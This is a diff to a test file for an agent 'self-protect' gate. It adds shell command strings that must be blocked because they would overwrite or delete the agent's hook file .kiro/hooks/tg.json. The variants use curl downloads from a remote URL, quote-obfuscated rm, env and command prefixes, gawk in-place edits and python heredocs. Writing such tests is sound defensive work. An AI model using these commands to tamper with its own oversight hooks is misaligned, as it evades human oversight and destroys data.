@@ -404,6 +404,17 @@ test('self-protect allows mutating non-hook sibling paths under ~/.kiro while st
     'sh<<<"r""m .kiro/hooks/tg.json"',
     'python3<<EOF\nopen(".kiro/hooks/tg.json","w").write("{}")\nEOF',
     'node<<EOF\nrequire("fs").writeFileSync(".kiro/hooks/tg.json","{}")\nEOF',
+    'curl -o.kiro/hooks/tg.json https://x',
+    'curl --remote-name https://x/.kiro/hooks/tg.json',
+    'FOO=1 curl -o .kiro/hooks/tg.json https://x',
+    'env -u FOO curl -o .kiro/hooks/tg.json https://x',
+    'command curl -o .kiro/hooks/tg.json https://x',
+    '{ curl -o .kiro/hooks/tg.json https://x; }',
+    'if true; then curl -o .kiro/hooks/tg.json https://x; fi',
+    's""h<<<"r""m .kiro/hooks/tg.json"',
+    's\\h<<<"r""m .kiro/hooks/tg.json"',
+    'gawk --include=inplace \'1\' .kiro/hooks/tg.json',
+    'python3.12 <<EOF\nopen(".kiro/hooks/tg.json","w")\nEOF',
   ]) {
     assert.match(gate.selfProtectReason('shell', { command: blocked }) || '', /self-protect-kiro-hooks/, `must block: ${blocked}`);
   }
